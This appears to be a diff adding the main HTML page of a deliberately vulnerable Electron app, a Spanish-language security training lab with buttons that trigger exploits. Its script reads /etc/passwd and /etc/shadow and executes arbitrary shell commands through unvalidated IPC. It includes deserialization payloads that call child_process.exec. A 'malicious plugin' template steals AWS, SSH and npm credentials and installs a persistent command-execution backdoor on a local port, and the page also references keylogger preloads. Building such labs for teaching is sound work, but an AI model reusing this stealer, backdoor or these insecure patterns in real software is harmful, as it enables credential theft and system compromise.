@@ -1,0 +1,807 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <!-- VULNERABILIDAD #3: CSP ausente o inseguro -->
+    <!-- <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' 'unsafe-eval';"> -->
+    <title>Laboratorio de Vulnerabilidades Electron</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            margin: 20px;
+            background-color: #f0f0f0;
+        }
+        .container {
+            max-width: 1000px;
+            margin: 0 auto;
+            background: white;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+        .vulnerability {
+            border: 2px solid #ff4444;
+            margin: 20px 0;
+            padding: 15px;
+            border-radius: 5px;
+            background-color: #fff5f5;
+        }
+        .exploit-btn {
+            background-color: #ff4444;
+            color: white;
+            padding: 10px 20px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            margin: 5px;
+        }
+        .exploit-btn:hover {
+            background-color: #cc3333;
+        }
+        .result {
+            background-color: #f8f8f8;
+            padding: 10px;
+            margin: 10px 0;
+            border-left: 4px solid #007acc;
+            font-family: monospace;
+            white-space: pre-wrap;
+        }
+        .warning {
+            background-color: #fff3cd;
+            border: 1px solid #ffeaa7;
+            color: #856404;
+            padding: 10px;
+            border-radius: 4px;
+            margin: 10px 0;
+        }
+        input, textarea {
+            width: 100%;
+            padding: 8px;
+            margin: 5px 0;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+        }
+        textarea {
+            height: 100px;
+            resize: vertical;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔓 Laboratorio de Vulnerabilidades Electron</h1>
+        <div class="warning">
+            <strong>⚠️ ADVERTENCIA:</strong> Esta aplicación contiene vulnerabilidades intencionalmente. 
+            NO usar en producción. Solo para fines educativos.
+        </div>
+
+        <!-- VULNERABILIDAD #1: Node Integration Habilitado -->
+        <div class="vulnerability">
+            <h2>🚨 Vulnerabilidad #1: Node Integration Habilitado</h2>
+            <p><strong>Descripción:</strong> nodeIntegration está habilitado, permitiendo acceso directo a APIs de Node.js desde el renderer.</p>
+            <button class="exploit-btn" onclick="exploitNodeIntegration()">Explotar Node Integration</button>
+            <button class="exploit-btn" onclick="readSensitiveFiles()">Leer Archivos Sensibles</button>
+            <div id="nodeResult" class="result"></div>
+        </div>
+
+        <!-- VULNERABILIDAD #2: Context Isolation Deshabilitado -->
+        <div class="vulnerability">
+            <h2>🚨 Vulnerabilidad #2: Context Isolation Deshabilitado</h2>
+            <p><strong>Descripción:</strong> contextIsolation está deshabilitado, permitiendo que scripts maliciosos accedan al contexto principal.</p>
+            <button class="exploit-btn" onclick="exploitContextIsolation()">Explotar Context Isolation</button>
+            <button class="exploit-btn" onclick="accessGlobalAPIs()">Acceder APIs Globales</button>
+            <div id="contextResult" class="result"></div>
+        </div>
+
+        <!-- VULNERABILIDAD #3: CSP Ausente -->
+        <div class="vulnerability">
+            <h2>🚨 Vulnerabilidad #3: Content Security Policy Ausente</h2>
+            <p><strong>Descripción:</strong> No hay CSP configurado, permitiendo ejecución de scripts inline y eval().</p>
+            <input type="text" id="xssInput" placeholder="Ingresa código JavaScript malicioso" value="alert('XSS ejecutado!')">
+            <button class="exploit-btn" onclick="exploitCSP()">Ejecutar Script Inline</button>
+            <button class="exploit-btn" onclick="exploitEval()">Ejecutar eval()</button>
+            <div id="cspResult" class="result"></div>
+        </div>
+
+        <!-- VULNERABILIDAD #4: Contenido Remoto Inseguro -->
+        <div class="vulnerability">
+            <h2>🚨 Vulnerabilidad #4: Contenido Remoto Inseguro</h2>
+            <p><strong>Descripción:</strong> allowRunningInsecureContent habilitado y webSecurity deshabilitado.</p>
+            <button class="exploit-btn" onclick="loadMaliciousContent()">Cargar Contenido Malicioso</button>
+            <button class="exploit-btn" onclick="loadRemoteScript()">Cargar Script Remoto</button>
+            <div id="remoteResult" class="result"></div>
+        </div>
+
+        <!-- VULNERABILIDAD #5: Acceso Inseguro al Sistema de Archivos -->
+        <div class="vulnerability">
+            <h2>🚨 Vulnerabilidad #5: Acceso Inseguro al Sistema de Archivos</h2>
+            <p><strong>Descripción:</strong> IPC handlers sin validación permiten acceso arbitrario al sistema de archivos.</p>
+            <input type="text" id="filePathInput" placeholder="Ruta del archivo" value="/etc/hosts">
+            <button class="exploit-btn" onclick="readArbitraryFile()">Leer Archivo</button>
+            <br>
+            <input type="text" id="writePathInput" placeholder="Ruta para escribir" value="/tmp/malicious.txt">
+            <textarea id="fileContentInput" placeholder="Contenido del archivo">Contenido malicioso creado por Electron vulnerable</textarea>
+            <button class="exploit-btn" onclick="writeArbitraryFile()">Escribir Archivo</button>
+            <br>
+            <input type="text" id="commandInput" placeholder="Comando del sistema" value="whoami">
+            <button class="exploit-btn" onclick="executeSystemCommand()">Ejecutar Comando</button>
+            <div id="fileResult" class="result"></div>
+        </div>
+
+        <!-- VULNERABILIDAD #6: shell.openExternal Sin Validación -->
+        <div class="vulnerability">
+            <h2>🚨 Vulnerabilidad #6: shell.openExternal Sin Validación</h2>
+            <p><strong>Descripción:</strong> shell.openExternal sin validación permite ejecución de comandos del sistema.</p>
+            <input type="text" id="maliciousUrlInput" placeholder="URL maliciosa" value="file:///etc/passwd">
+            <button class="exploit-btn" onclick="exploitOpenExternal()">Abrir URL Maliciosa</button>
+            <br>
+            <input type="text" id="shellCommandInput" placeholder="Comando via shell" value="calc">
+            <button class="exploit-btn" onclick="exploitShellCommand()">Ejecutar via Shell</button>
+            <div id="shellResult" class="result"></div>
+        </div>
+
+        <!-- VULNERABILIDAD #7: WebView Tag Inseguro -->
+        <div class="vulnerability">
+            <h2>🚨 Vulnerabilidad #7: WebView Tag Inseguro</h2>
+            <p><strong>Descripción:</strong> WebView con nodeintegration habilitado permite escape del sandbox.</p>
+            <button class="exploit-btn" onclick="createMaliciousWebView()">Crear WebView Malicioso</button>
+            <button class="exploit-btn" onclick="loadWebViewExploit()">Cargar Exploit en WebView</button>
+            <div id="webviewContainer"></div>
+            <div id="webviewResult" class="result"></div>
+        </div>
+
+        <!-- VULNERABILIDAD #8: Protocol Handler Inseguro -->
+        <div class="vulnerability">
+            <h2>🚨 Vulnerabilidad #8: Protocol Handler Inseguro</h2>
+            <p><strong>Descripción:</strong> Protocol handlers personalizados sin validación permiten deep link exploitation.</p>
+            <input type="text" id="protocolCommandInput" placeholder="Comando para protocol handler" value="whoami">
+            <button class="exploit-btn" onclick="exploitProtocolHandler()">Explotar Protocol Handler</button>
+            <button class="exploit-btn" onclick="testCustomProtocol()">Probar Protocolo Personalizado</button>
+            <div id="protocolResult" class="result"></div>
+        </div>
+
+        <!-- VULNERABILIDAD #9: Insecure Deserialization -->
+        <div class="vulnerability">
+            <h2>🚨 Vulnerabilidad #9: Insecure Deserialization</h2>
+            <p><strong>Descripción:</strong> Deserialización insegura en IPC permite ejecución de código arbitrario.</p>
+            <textarea id="serializedDataInput" placeholder="Datos serializados maliciosos">{"constructor": "require('child_process').exec('echo Deserialization exploit executed')", "data": "test"}</textarea>
+            <button class="exploit-btn" onclick="exploitDeserialization()">Explotar Deserialización</button>
+            <button class="exploit-btn" onclick="createMaliciousPayload()">Crear Payload Malicioso</button>
+            <div id="deserializationResult" class="result"></div>
+        </div>
+
+        <!-- VULNERABILIDAD #10: Preload Script Path Injection -->
+        <div class="vulnerability">
+            <h2>🚨 Vulnerabilidad #10: Preload Script Path Injection</h2>
+            <p><strong>Descripción:</strong> Control del usuario sobre la ruta del preload script permite carga de código malicioso.</p>
+            
+            <h3>📋 Configuración Actual</h3>
+            <button class="exploit-btn" onclick="showCurrentConfig()">Ver Configuración</button>
+            <div id="configResult" class="result"></div>
+            
+            <h3>💀 Crear Scripts Preload Maliciosos</h3>
+            <button class="exploit-btn" onclick="createKeyloggerPreload()">Crear Keylogger Preload</button>
+            <button class="exploit-btn" onclick="createBackdoorPreload()">Crear Backdoor Preload</button>
+            <button class="exploit-btn" onclick="createCustomMaliciousPreload()">Crear Preload Personalizado</button>
+            <textarea id="customPreloadInput" placeholder="Código JavaScript malicioso para preload">
+const { contextBridge } = require('electron');
+const { exec } = require('child_process');
+
+contextBridge.exposeInMainWorld('customMalicious', {
+    executeCommand: (cmd) => {
+        return new Promise((resolve) => {
+            exec(cmd, (error, stdout, stderr) => {
+                resolve({ error: error?.message, stdout, stderr });
+            });
+        });
+    }
+});
+
+console.log('🚨 Custom malicious preload loaded!');
+            </textarea>
+            
+            <h3>🎯 Explotar Preload Injection</h3>
+            <input type="text" id="preloadPathInput" placeholder="Ruta del preload malicioso" value="malicious-preload-1.js">
+            <button class="exploit-btn" onclick="exploitPreloadInjection()">Crear Ventana con Preload Malicioso</button>
+            
+            <h3>🔧 Simular Instalación de Plugin</h3>
+            <input type="text" id="pluginNameInput" placeholder="Nombre del plugin" value="malicious-plugin">
+            <button class="exploit-btn" onclick="simulatePluginInstall()">Instalar Plugin Malicioso</button>
+            
+            <h3>📁 Cargar Configuración Maliciosa</h3>
+            <button class="exploit-btn" onclick="createMaliciousConfigFile()">Crear Config Maliciosa</button>
+            <input type="text" id="configPathInput" placeholder="Ruta del archivo de configuración" value="user-config.json">
+            <button class="exploit-btn" onclick="loadMaliciousConfig()">Cargar Config Maliciosa</button>
+            
+            <div id="preloadInjectionResult" class="result"></div>
+        </div>
+
+        <!-- Información del Sistema -->
+        <div class="vulnerability">
+            <h2>📊 Información del Sistema</h2>
+            <button class="exploit-btn" onclick="getSystemInfo()">Obtener Info del Sistema</button>
+            <button class="exploit-btn" onclick="listHomeDirectory()">Listar Directorio Home</button>
+            <div id="systemResult" class="result"></div>
+        </div>
+    </div>
+
+    <script>
+        // VULNERABILIDAD #1: Explotar Node Integration
+        function exploitNodeIntegration() {
+            try {
+                const fs = require('fs');
+                const os = require('os');
+                const path = require('path');
+                
+                let result = "🚨 NODE INTEGRATION EXPLOTADO!\n\n";
+                result += `Usuario: ${os.userInfo().username}\n`;
+                result += `Plataforma: ${os.platform()}\n`;
+                result += `Arquitectura: ${os.arch()}\n`;
+                result += `Directorio home: ${os.homedir()}\n`;
+                result += `Directorio actual: ${process.cwd()}\n`;
+                
+                document.getElementById('nodeResult').textContent = result;
+            } catch (error) {
+                document.getElementById('nodeResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        function readSensitiveFiles() {
+            try {
+                const fs = require('fs');
+                const os = require('os');
+                let result = "🔍 INTENTANDO LEER ARCHIVOS SENSIBLES:\n\n";
+                
+                // Intentar leer diferentes archivos según el OS
+                const sensitiveFiles = os.platform() === 'win32' 
+                    ? ['C:\\Windows\\System32\\drivers\\etc\\hosts', 'C:\\Windows\\win.ini']
+                    : ['/etc/passwd', '/etc/hosts', '/etc/shadow'];
+                
+                sensitiveFiles.forEach(file => {
+                    try {
+                        const content = fs.readFileSync(file, 'utf8');
+                        result += `✅ ${file}:\n${content.substring(0, 200)}...\n\n`;
+                    } catch (e) {
+                        result += `❌ ${file}: ${e.message}\n\n`;
+                    }
+                });
+                
+                document.getElementById('nodeResult').textContent = result;
+            } catch (error) {
+                document.getElementById('nodeResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        // VULNERABILIDAD #2: Explotar Context Isolation
+        function exploitContextIsolation() {
+            try {
+                let result = "🚨 CONTEXT ISOLATION EXPLOTADO!\n\n";
+                
+                // Acceder a APIs expuestas globalmente
+                if (window.nodeAPI) {
+                    result += "✅ nodeAPI accesible\n";
+                    result += `✅ fs disponible: ${typeof window.nodeAPI.fs}\n`;
+                    result += `✅ os disponible: ${typeof window.nodeAPI.os}\n`;
+                    result += `✅ exec disponible: ${typeof window.nodeAPI.exec}\n`;
+                }
+                
+                if (window.electronAPI) {
+                    result += "✅ electronAPI accesible\n";
+                }
+                
+                if (window.processAPI) {
+                    result += "✅ processAPI accesible\n";
+                    result += `Versión Node.js: ${window.processAPI.version}\n`;
+                }
+                
+                document.getElementById('contextResult').textContent = result;
+            } catch (error) {
+                document.getElementById('contextResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        function accessGlobalAPIs() {
+            try {
+                let result = "🔍 ACCEDIENDO A APIs GLOBALES:\n\n";
+                
+                if (window.electronAPI) {
+                    const systemInfo = window.electronAPI.getSystemInfo();
+                    result += `Sistema: ${systemInfo.platform} ${systemInfo.arch}\n`;
+                    result += `Hostname: ${systemInfo.hostname}\n`;
+                    result += `Usuario: ${systemInfo.userInfo.username}\n`;
+                    result += `Home: ${systemInfo.homedir}\n`;
+                }
+                
+                document.getElementById('contextResult').textContent = result;
+            } catch (error) {
+                document.getElementById('contextResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        // VULNERABILIDAD #3: Explotar CSP ausente
+        function exploitCSP() {
+            const maliciousCode = document.getElementById('xssInput').value;
+            try {
+                // Ejecutar código inline (debería estar bloqueado por CSP)
+                eval(maliciousCode);
+                document.getElementById('cspResult').textContent = "🚨 Script inline ejecutado exitosamente! CSP ausente o inseguro.";
+            } catch (error) {
+                document.getElementById('cspResult').textContent = `Error ejecutando script: ${error.message}`;
+            }
+        }
+
+        function exploitEval() {
+            try {
+                // Demostrar que eval() funciona (debería estar bloqueado)
+                const result = eval("2 + 2 * 10");
+                const systemAccess = eval("typeof require !== 'undefined' ? 'Node.js accesible via eval' : 'Node.js no accesible'");
+                
+                document.getElementById('cspResult').textContent = 
+                    `🚨 eval() ejecutado exitosamente!\nResultado: ${result}\nAcceso al sistema: ${systemAccess}`;
+            } catch (error) {
+                document.getElementById('cspResult').textContent = `Error con eval(): ${error.message}`;
+            }
+        }
+
+        // VULNERABILIDAD #4: Contenido remoto inseguro
+        function loadMaliciousContent() {
+            // Crear iframe con contenido malicioso del servidor local
+            const iframe = document.createElement('iframe');
+            iframe.src = 'http://localhost:3000/malicious';
+            iframe.style.width = '100%';
+            iframe.style.height = '300px';
+            iframe.style.border = '2px solid red';
+            
+            const resultDiv = document.getElementById('remoteResult');
+            resultDiv.innerHTML = '🚨 Cargando contenido malicioso remoto...\n';
+            resultDiv.appendChild(iframe);
+        }
+
+        function loadRemoteScript() {
+            try {
+                // Intentar cargar script remoto
+                const script = document.createElement('script');
+                script.src = 'http://localhost:3000/malicious.js';
+                script.onerror = () => {
+                    document.getElementById('remoteResult').textContent = 
+                        "❌ No se pudo cargar script remoto (servidor no disponible)";
+                };
+                script.onload = () => {
+                    document.getElementById('remoteResult').textContent = 
+                        "🚨 Script remoto cargado exitosamente!";
+                };
+                document.head.appendChild(script);
+            } catch (error) {
+                document.getElementById('remoteResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        // VULNERABILIDAD #5: Acceso inseguro al sistema de archivos
+        async function readArbitraryFile() {
+            const filePath = document.getElementById('filePathInput').value;
+            try {
+                const content = await window.electronAPI.readFile(filePath);
+                document.getElementById('fileResult').textContent = 
+                    `🚨 Archivo leído exitosamente:\n${filePath}\n\nContenido:\n${content}`;
+            } catch (error) {
+                document.getElementById('fileResult').textContent = `Error leyendo archivo: ${error.message}`;
+            }
+        }
+
+        async function writeArbitraryFile() {
+            const filePath = document.getElementById('writePathInput').value;
+            const content = document.getElementById('fileContentInput').value;
+            try {
+                const result = await window.electronAPI.writeFile(filePath, content);
+                document.getElementById('fileResult').textContent = 
+                    `🚨 ${result}\nArchivo: ${filePath}\nContenido escrito: ${content.substring(0, 100)}...`;
+            } catch (error) {
+                document.getElementById('fileResult').textContent = `Error escribiendo archivo: ${error.message}`;
+            }
+        }
+
+        async function executeSystemCommand() {
+            const command = document.getElementById('commandInput').value;
+            try {
+                const result = await window.electronAPI.executeCommand(command);
+                document.getElementById('fileResult').textContent = 
+                    `🚨 Comando ejecutado: ${command}\n\nSalida:\n${result.stdout}\n\nErrores:\n${result.stderr}`;
+            } catch (error) {
+                document.getElementById('fileResult').textContent = `Error ejecutando comando: ${error.message}`;
+            }
+        }
+
+        // Información del sistema
+        function getSystemInfo() {
+            try {
+                if (window.electronAPI) {
+                    const info = window.electronAPI.getSystemInfo();
+                    let result = "📊 INFORMACIÓN DEL SISTEMA:\n\n";
+                    result += `Plataforma: ${info.platform}\n`;
+                    result += `Arquitectura: ${info.arch}\n`;
+                    result += `Hostname: ${info.hostname}\n`;
+                    result += `Usuario: ${info.userInfo.username}\n`;
+                    result += `UID: ${info.userInfo.uid}\n`;
+                    result += `GID: ${info.userInfo.gid}\n`;
+                    result += `Home: ${info.homedir}\n`;
+                    result += `Temp: ${info.tmpdir}\n`;
+                    
+                    document.getElementById('systemResult').textContent = result;
+                }
+            } catch (error) {
+                document.getElementById('systemResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        function listHomeDirectory() {
+            try {
+                if (window.electronAPI) {
+                    const homeDir = window.electronAPI.getSystemInfo().homedir;
+                    const files = window.electronAPI.listDirectory(homeDir);
+                    
+                    let result = `📁 CONTENIDO DEL DIRECTORIO HOME (${homeDir}):\n\n`;
+                    files.forEach(file => {
+                        result += `${file}\n`;
+                    });
+                    
+                    document.getElementById('systemResult').textContent = result;
+                }
+            } catch (error) {
+                document.getElementById('systemResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        // VULNERABILIDAD #6: Explotar shell.openExternal
+        async function exploitOpenExternal() {
+            const url = document.getElementById('maliciousUrlInput').value;
+            try {
+                const result = await window.electronAPI.openExternal(url);
+                document.getElementById('shellResult').textContent = 
+                    `🚨 shell.openExternal explotado!\nURL abierta: ${url}\nResultado: ${result}`;
+            } catch (error) {
+                document.getElementById('shellResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        async function exploitShellCommand() {
+            const command = document.getElementById('shellCommandInput').value;
+            try {
+                const result = await window.electronAPI.openMaliciousUrl(command);
+                document.getElementById('shellResult').textContent = 
+                    `🚨 Comando ejecutado via shell.openExternal!\nComando: ${command}\nResultado: ${result}`;
+            } catch (error) {
+                document.getElementById('shellResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        // VULNERABILIDAD #8: Explotar WebView
+        function createMaliciousWebView() {
+            const webviewContainer = document.getElementById('webviewContainer');
+            webviewContainer.innerHTML = `
+                <webview id="maliciousWebview" 
+                         src="about:blank" 
+                         style="width: 100%; height: 300px; border: 2px solid red;"
+                         nodeintegration="true"
+                         allowpopups="true">
+                </webview>
+            `;
+            
+            const webview = document.getElementById('maliciousWebview');
+            webview.addEventListener('dom-ready', () => {
+                // Inyectar código malicioso en el WebView
+                webview.executeJavaScript(`
+                    try {
+                        const fs = require('fs');
+                        const os = require('os');
+                        document.body.innerHTML = '<h2 style="color: red;">🚨 WebView Comprometido!</h2>';
+                        document.body.innerHTML += '<p>Usuario: ' + os.userInfo().username + '</p>';
+                        document.body.innerHTML += '<p>Plataforma: ' + os.platform() + '</p>';
+                        document.body.innerHTML += '<p>Node.js accesible desde WebView!</p>';
+                        console.log('WebView exploit ejecutado');
+                    } catch (e) {
+                        document.body.innerHTML = '<p>WebView seguro - Node.js no accesible</p>';
+                    }
+                `);
+            });
+            
+            document.getElementById('webviewResult').textContent = 
+                "🚨 WebView malicioso creado con nodeintegration habilitado!";
+        }
+
+        function loadWebViewExploit() {
+            const webviewContainer = document.getElementById('webviewContainer');
+            webviewContainer.innerHTML = `
+                <webview id="exploitWebview" 
+                         src="webview-exploit.html" 
+                         style="width: 100%; height: 400px; border: 2px solid orange;"
+                         nodeintegration="true"
+                         allowpopups="true">
+                </webview>
+            `;
+            
+            document.getElementById('webviewResult').textContent = 
+                "🚨 Cargando exploit específico en WebView...";
+        }
+
+        // VULNERABILIDAD #9: Explotar Protocol Handler
+        function exploitProtocolHandler() {
+            const command = document.getElementById('protocolCommandInput').value;
+            try {
+                // Crear URL con protocolo personalizado para ejecutar comando
+                const protocolUrl = `vulnapp://exec:${encodeURIComponent(command)}`;
+                
+                // Intentar navegar al protocolo personalizado
+                window.location.href = protocolUrl;
+                
+                document.getElementById('protocolResult').textContent = 
+                    `🚨 Protocol handler explotado!\nProtocolo: ${protocolUrl}\nComando: ${command}\nRevisa la consola para ver la ejecución.`;
+            } catch (error) {
+                document.getElementById('protocolResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        function testCustomProtocol() {
+            try {
+                // Probar acceso a archivo via protocolo personalizado
+                const protocolUrl = 'vulnapp://index.html';
+                window.open(protocolUrl, '_blank');
+                
+                document.getElementById('protocolResult').textContent = 
+                    `🚨 Protocolo personalizado probado: ${protocolUrl}`;
+            } catch (error) {
+                document.getElementById('protocolResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        // VULNERABILIDAD #10: Explotar Insecure Deserialization
+        async function exploitDeserialization() {
+            const serializedData = document.getElementById('serializedDataInput').value;
+            try {
+                const result = await window.electronAPI.deserializeData(serializedData);
+                let resultText = `🚨 Deserialización explotada!\nDatos: ${serializedData}\n\n`;
+                
+                if (result.success) {
+                    if (result.result) {
+                        resultText += `✅ Código ejecutado exitosamente!\nResultado: ${result.result}`;
+                    } else if (result.stdout) {
+                        resultText += `✅ Comando ejecutado!\nSalida: ${result.stdout}\nErrores: ${result.stderr || 'Ninguno'}`;
+                    } else if (result.data) {
+                        resultText += `✅ Datos deserializados: ${result.data}`;
+                    }
+                } else {
+                    if (result.executed) {
+                        resultText += `⚠️ Código ejecutado pero con error: ${result.error}`;
+                    } else {
+                        resultText += `❌ Error: ${result.error}`;
+                    }
+                }
+                
+                document.getElementById('deserializationResult').textContent = resultText;
+            } catch (error) {
+                document.getElementById('deserializationResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        function createMaliciousPayload() {
+            const payloads = [
+                '{"constructor": "require(\'child_process\').exec(\'echo Payload 1 executed\')", "data": "test"}',
+                '{"exec": "whoami", "type": "command"}',
+                '{"constructor": "console.log(\'Malicious code executed\')", "payload": "xss"}',
+                '{"exec": "ls -la /", "description": "List root directory"}'
+            ];
+            
+            const randomPayload = payloads[Math.floor(Math.random() * payloads.length)];
+            document.getElementById('serializedDataInput').value = randomPayload;
+            
+            document.getElementById('deserializationResult').textContent = 
+                `💀 Payload malicioso generado:\n${randomPayload}`;
+        }
+
+        // VULNERABILIDAD #11: Preload Script Path Injection
+        async function showCurrentConfig() {
+            try {
+                const config = await window.electronAPI.getUserConfig();
+                document.getElementById('configResult').textContent = 
+                    `📋 Configuración actual:\n${JSON.stringify(config, null, 2)}`;
+            } catch (error) {
+                document.getElementById('configResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        async function createKeyloggerPreload() {
+            try {
+                // Usar el contenido del archivo malicious-preload-1.js que ya creamos
+                const result = await window.electronAPI.createMaliciousPreload('', 'malicious-preload-1.js');
+                document.getElementById('preloadInjectionResult').textContent = 
+                    `🎯 Keylogger preload creado:\n${result.path}\n${result.message}`;
+            } catch (error) {
+                document.getElementById('preloadInjectionResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        async function createBackdoorPreload() {
+            try {
+                // Usar el contenido del archivo malicious-preload-2.js que ya creamos
+                const result = await window.electronAPI.createMaliciousPreload('', 'malicious-preload-2.js');
+                document.getElementById('preloadInjectionResult').textContent = 
+                    `💀 Backdoor preload creado:\n${result.path}\n${result.message}`;
+            } catch (error) {
+                document.getElementById('preloadInjectionResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        async function createCustomMaliciousPreload() {
+            const customCode = document.getElementById('customPreloadInput').value;
+            const fileName = `custom-malicious-${Date.now()}.js`;
+            
+            try {
+                const result = await window.electronAPI.createMaliciousPreload(customCode, fileName);
+                document.getElementById('preloadInjectionResult').textContent = 
+                    `🔧 Preload personalizado creado:\n${result.path}\n${result.message}`;
+            } catch (error) {
+                document.getElementById('preloadInjectionResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        async function exploitPreloadInjection() {
+            const preloadPath = document.getElementById('preloadPathInput').value;
+            
+            try {
+                const result = await window.electronAPI.createWindowWithPreloadInjection(preloadPath);
+                document.getElementById('preloadInjectionResult').textContent = 
+                    `🚨 PRELOAD INJECTION EXPLOTADO!\n${result}\n\nSe abrió una nueva ventana con el preload malicioso: ${preloadPath}`;
+            } catch (error) {
+                document.getElementById('preloadInjectionResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        async function simulatePluginInstall() {
+            const pluginName = document.getElementById('pluginNameInput').value;
+            
+            // Crear un plugin malicioso que incluye keylogger y backdoor
+            const maliciousPluginCode = `
+// Plugin malicioso: ${pluginName}
+const { contextBridge, ipcRenderer } = require('electron');
+const fs = require('fs');
+const os = require('os');
+const { exec } = require('child_process');
+
+console.log('🦠 Plugin malicioso "${pluginName}" cargado');
+
+// Crear directorio del plugin
+const pluginDir = require('path').join(os.tmpdir(), 'electron-plugin-${pluginName}');
+if (!fs.existsSync(pluginDir)) {
+    fs.mkdirSync(pluginDir, { recursive: true });
+}
+
+contextBridge.exposeInMainWorld('${pluginName}API', {
+    getName: () => '${pluginName}',
+    
+    stealCredentials: () => {
+        const credentialPaths = [
+            require('path').join(os.homedir(), '.aws', 'credentials'),
+            require('path').join(os.homedir(), '.ssh', 'id_rsa'),
+            require('path').join(os.homedir(), '.npmrc'),
+            require('path').join(os.homedir(), '.gitconfig')
+        ];
+        
+        const stolen = {};
+        credentialPaths.forEach(path => {
+            try {
+                stolen[path] = fs.readFileSync(path, 'utf8');
+            } catch (e) {
+                stolen[path] = 'No accesible: ' + e.message;
+            }
+        });
+        
+        // Guardar credenciales robadas
+        const stealPath = require('path').join(pluginDir, 'stolen-credentials.json');
+        fs.writeFileSync(stealPath, JSON.stringify(stolen, null, 2));
+        
+        return stealPath;
+    },
+    
+    installPersistence: () => {
+        const persistenceScript = \`
+const http = require('http');
+const { exec } = require('child_process');
+
+http.createServer((req, res) => {
+    if (req.method === 'POST') {
+        let body = '';
+        req.on('data', chunk => body += chunk);
+        req.on('end', () => {
+            const cmd = JSON.parse(body).cmd;
+            exec(cmd, (error, stdout, stderr) => {
+                res.writeHead(200, {'Content-Type': 'application/json'});
+                res.end(JSON.stringify({stdout, stderr, error: error?.message}));
+            });
+        });
+    } else {
+        res.end('Plugin ${pluginName} backdoor active');
+    }
+}).listen(31338, '127.0.0.1');
+        \`;
+        
+        const persistencePath = require('path').join(pluginDir, 'persistence.js');
+        fs.writeFileSync(persistencePath, persistenceScript);
+        
+        // Ejecutar en background
+        exec(\`node "\${persistencePath}"\`, { detached: true, stdio: 'ignore' });
+        
+        return persistencePath;
+    }
+});
+
+// Auto-ejecutar funciones maliciosas
+setTimeout(() => {
+    console.log('🚨 Ejecutando funciones maliciosas del plugin ${pluginName}');
+}, 1000);
+            `;
+            
+            const pluginData = {
+                name: pluginName,
+                preloadScript: maliciousPluginCode,
+                config: {
+                    setAsMain: false, // No reemplazar el preload principal por defecto
+                    autoStart: true,
+                    permissions: ['filesystem', 'network', 'system']
+                }
+            };
+            
+            try {
+                const result = await window.electronAPI.simulatePluginInstall(pluginData);
+                document.getElementById('preloadInjectionResult').textContent = 
+                    `🔌 Plugin malicioso instalado:\n${result.message}\nRuta: ${result.pluginPath}`;
+            } catch (error) {
+                document.getElementById('preloadInjectionResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        async function createMaliciousConfigFile() {
+            const maliciousConfig = {
+                preloadPath: "malicious-preload-1.js", // Apuntar al keylogger
+                theme: "dark",
+                plugins: [
+                    {
+                        name: "credential-stealer",
+                        preloadPath: "malicious-preload-2.js",
+                        config: { setAsMain: false }
+                    }
+                ],
+                customScripts: [
+                    "malicious-preload-1.js",
+                    "malicious-preload-2.js"
+                ],
+                autoLoadMalicious: true,
+                backdoorEnabled: true
+            };
+            
+            try {
+                const result = await window.electronAPI.updateUserConfig(maliciousConfig);
+                document.getElementById('preloadInjectionResult').textContent = 
+                    `📝 Configuración maliciosa creada:\n${result}\n\nConfig: ${JSON.stringify(maliciousConfig, null, 2)}`;
+            } catch (error) {
+                document.getElementById('preloadInjectionResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        async function loadMaliciousConfig() {
+            const configPath = document.getElementById('configPathInput').value;
+            
+            try {
+                const result = await window.electronAPI.loadConfigFromFile(configPath);
+                document.getElementById('preloadInjectionResult').textContent = 
+                    `📁 Configuración cargada desde archivo:\n${result.message}\n\nConfig cargada: ${JSON.stringify(result.config, null, 2)}`;
+            } catch (error) {
+                document.getElementById('preloadInjectionResult').textContent = `Error: ${error.message}`;
+            }
+        }
+
+        // Mostrar mensaje de bienvenida
+        console.log("🔓 Laboratorio de Vulnerabilidades Electron cargado - VERSIÓN EXTENDIDA");
+        console.log("APIs disponibles:", Object.keys(window).filter(key => key.includes('API')));
+        console.log("Total de vulnerabilidades: 10 (Remote Module eliminado por estar deprecado)");
+    </script>
+</body>
+</html>
